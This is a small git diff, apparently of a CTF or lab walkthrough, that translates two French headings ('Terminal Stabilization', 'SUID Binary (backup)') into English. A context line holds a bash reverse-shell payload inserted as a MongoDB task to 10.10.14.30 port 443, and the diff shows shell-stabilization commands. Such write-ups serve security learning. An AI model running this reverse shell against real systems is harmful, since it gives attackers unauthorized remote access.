@@ -331,7 +331,7 @@ db.tasks.insert({  cmd: "bash -c 'bash -i >&/dev/tcp/10.10.14.30/443 0>&1'"})
 
 <figure><img src="../../../.gitbook/assets/image (845).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitemeent de la terminal
+#### Terminal Stabilization
 
 ```bash
 script /dev/null -c bash
@@ -350,7 +350,7 @@ stty rows 44 columns 184
 
 ## Privilege Escalation
 
-### SUID - Binaire (backup)
+### SUID Binary (backup)
 
 To search for files with the enabled SUID bit, the following command is used:
 
